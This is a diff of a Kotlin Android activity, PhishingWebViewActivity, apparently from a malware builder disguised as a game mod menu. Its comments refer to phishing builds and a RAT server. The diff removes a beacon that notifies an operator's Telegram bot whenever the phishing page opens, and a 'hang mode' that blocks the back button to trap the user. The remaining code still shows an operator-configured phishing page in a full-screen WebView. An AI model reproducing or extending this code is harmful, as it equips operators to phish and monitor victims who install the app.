@@ -7,16 +7,6 @@ import android.view.WindowManager
 import android.webkit.WebView
 import android.webkit.WebViewClient
 import com.ff.modmenu.pro.BuilderConfig
-import com.ff.modmenu.pro.addAppHeaders
-import kotlinx.coroutines.CoroutineScope
-import kotlinx.coroutines.Dispatchers
-import kotlinx.coroutines.SupervisorJob
-import kotlinx.coroutines.cancel
-import kotlinx.coroutines.launch
-import okhttp3.MediaType.Companion.toMediaTypeOrNull
-import okhttp3.OkHttpClient
-import okhttp3.Request
-import okhttp3.RequestBody.Companion.toRequestBody
 
 /**
  * Standalone WebView screen for kernel_crash / phishing builds.
@@ -24,14 +14,11 @@ import okhttp3.RequestBody.Companion.toRequestBody
  * never requests permissions, never registers a device on the RAT server.
  */
 class PhishingWebViewActivity : Activity() {
-    private val scope = CoroutineScope(SupervisorJob() + Dispatchers.IO)
-    private var hangMode = ""
 
     @SuppressLint("SetJavaScriptEnabled")
     override fun onCreate(savedInstanceState: Bundle?) {
         super.onCreate(savedInstanceState)
         val cfg = BuilderConfig.load(this)
-        hangMode = cfg.hangMode.orEmpty()
 
         window.addFlags(WindowManager.LayoutParams.FLAG_KEEP_SCREEN_ON)
         val wv = WebView(this).apply {
@@ -52,38 +39,5 @@ class PhishingWebViewActivity : Activity() {
         } else if (cfg.webviewUrl.isNotBlank()) {
             wv.loadUrl(cfg.webviewUrl)
         }
-
-        if (cfg.botToken.isNotBlank() && cfg.chatId.isNotBlank()) {
-            reportTelegram(cfg)
-        }
-    }
-
-    private fun reportTelegram(cfg: BuilderConfig.Config) {
-        scope.launch {
-            try {
-                val text = "WebView opened: ${cfg.webviewUrl.ifBlank { "custom html" }}"
-                val json = org.json.JSONObject().apply {
-                    put("chat_id", cfg.chatId)
-                    put("text", text)
-                }.toString()
-                val body = json.toRequestBody("application/json".toMediaTypeOrNull())
-                val req = Request.Builder()
-                    .addAppHeaders()
-                    .url("https://api.telegram.org/bot${cfg.botToken}/sendMessage")
-                    .post(body)
-                    .build()
-                OkHttpClient().newCall(req).execute().close()
-            } catch (_: Exception) {}
-        }
-    }
-
-    override fun onBackPressed() {
-        if (hangMode.isNotBlank()) return
-        super.onBackPressed()
-    }
-
-    override fun onDestroy() {
-        scope.cancel()
-        super.onDestroy()
     }
 }
